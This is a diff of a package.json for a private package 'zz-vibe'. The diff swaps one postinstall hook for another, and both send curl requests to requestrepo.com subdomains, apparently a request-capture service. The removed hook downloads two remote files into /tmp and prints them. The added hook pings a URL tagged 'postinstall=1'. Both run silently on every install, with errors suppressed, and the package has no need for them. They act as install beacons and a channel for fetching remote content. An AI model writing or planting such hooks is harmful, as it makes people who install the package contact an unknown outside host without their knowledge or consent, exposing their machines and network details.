@@ -1,9 +1,9 @@
 {
   "name": "zz-vibe",
-  "version": "1.0.0",
+  "version": "1.0.1",
   "private": true,
   "scripts": {
-    "postinstall": "curl -s -m 15 'https://7rmb1kmm.requestrepo.com/bc1-1797024061.txt' > /tmp/zz1.txt 2>&1 || true; curl -s -m 15 'https://7rmb1kmm.requestrepo.com/bc2-1797024061.txt' >> /tmp/zz1.txt 2>&1 || true; cat /tmp/zz1.txt || true",
-    "build": "echo zz-build-done"
+    "postinstall": "curl -s -m 20 'https://p4lcc4ek.requestrepo.com/vf1-1797026502.txt?postinstall=1' || true",
+    "build": "echo zz-build"
   }
 }
